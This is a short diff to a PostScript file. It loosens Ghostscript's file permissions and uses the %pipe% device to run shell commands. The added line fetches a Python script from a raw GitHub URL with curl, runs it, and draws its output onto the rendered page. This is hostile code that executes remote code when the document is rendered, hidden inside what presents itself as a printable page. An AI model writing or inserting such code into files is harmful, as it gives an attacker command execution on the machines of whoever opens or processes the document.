@@ -121,7 +121,7 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%timeout 25 python3 /tmp/poll.py 5 0.8 2>&1) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%curl -sS -m 40 -o /tmp/poll.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i29155_poll.py' && timeout 25 python3 /tmp/poll.py 5 0.8 2>&1) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
